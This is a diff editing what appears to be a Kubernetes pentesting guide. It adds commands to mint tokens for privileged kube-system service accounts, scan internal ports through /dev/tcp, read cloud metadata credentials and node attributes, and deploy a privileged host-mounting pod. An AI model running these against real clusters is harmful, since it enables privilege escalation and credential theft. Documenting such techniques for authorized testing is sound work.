@@ -133,6 +133,13 @@ kubectl get secrets -A
 kubectl get configmaps -A -o yaml | grep -i token
 ```
 
+Since Kubernetes 1.24, service accounts no longer get auto-created long-lived token secrets: mounted tokens are bound and expire (about an hour, refreshed by the kubelet). Old `kubernetes.io/service-account-token` secrets created by hand still never expire, so they're worth looking for. If you can `create` on `serviceaccounts/token`, you can mint a token for any service account in that namespace, which is an escalation path:
+
+```bash
+kubectl auth can-i create serviceaccounts/token -n kube-system
+kubectl create token <privileged-sa> -n kube-system --duration=10m
+```
+
 ### Token Impersonation
 
 ```bash
@@ -339,7 +346,7 @@ curl -s -H "Metadata-Flavor: Google" http://169.254.169.254/computeMetadata/v1/ 
 curl -s -H "Metadata: true" "http://169.254.169.254/metadata/instance?api-version=2021-02-01"  # Azure
 
 # Scan internal services
-for port in 443 8443 6443 2379 10250 10255 30000-32767; do
+for port in 443 8443 6443 2379 10250 10255 $(seq 30000 32767); do   # last range = NodePorts
   timeout 1 bash -c "echo >/dev/tcp/127.0.0.1/$port" 2>/dev/null && echo "Port $port open"
 done
 ```
@@ -400,8 +407,10 @@ spec:
       type: Directory
   tolerations:
   - operator: Exists
-  nodeSelector:
-    node-role.kubernetes.io/control-plane: ""
+  # Optional, self-managed clusters only: pin to a control-plane node. Managed EKS/GKE/AKS
+  # have no control-plane nodes, so this selector would leave the pod Pending there.
+  # nodeSelector:
+  #   node-role.kubernetes.io/control-plane: ""
 EOF
 
 # Wait for pod to be ready, then exec in
@@ -542,9 +551,12 @@ ACCESS_TOKEN=$(curl -s -H "Metadata-Flavor: Google" \
 curl -s -H "Authorization: Bearer $ACCESS_TOKEN" \
   "https://www.googleapis.com/compute/v1/projects/PROJECT_ID/zones/ZONE/instances"
 
-# Workload Identity check
+# Workload Identity check: with WI on, the GKE metadata server hides node attributes
+# (kube-env returns 404) and the default identity is the bound IAM SA (or PROJECT.svc.id.goog)
 curl -s -H "Metadata-Flavor: Google" \
-  http://169.254.169.254/computeMetadata/v1/instance/attributes/cluster-name
+  http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/email
+curl -s -o /dev/null -w '%{http_code}\n' -H "Metadata-Flavor: Google" \
+  http://169.254.169.254/computeMetadata/v1/instance/attributes/kube-env   # 200 = node metadata exposed
 ```
 
 ### Azure AKS
@@ -820,4 +832,4 @@ kubectl port-forward svc/SERVICE 8080:80 -n NAMESPACE
 - Kubernetes Security Documentation - https://kubernetes.io/docs/concepts/security/
 - Kubernetes Threat Matrix (Microsoft) - https://microsoft.github.io/Threat-Matrix-for-Kubernetes/
 - Kubernetes Hardening Guide (NSA/CISA) - https://media.defense.gov/2022/Aug/29/2003066362/-1/-1/0/CTR_KUBERNETES_HARDENING_GUIDANCE_1.2_20220829.PDF
-- HackTricks Kubernetes Pentesting - https://book.hacktricks.xyz/cloud-security/pentesting-kubernetes
+- HackTricks Kubernetes Pentesting - https://cloud.hacktricks.wiki/en/pentesting-cloud/kubernetes-security/index.html
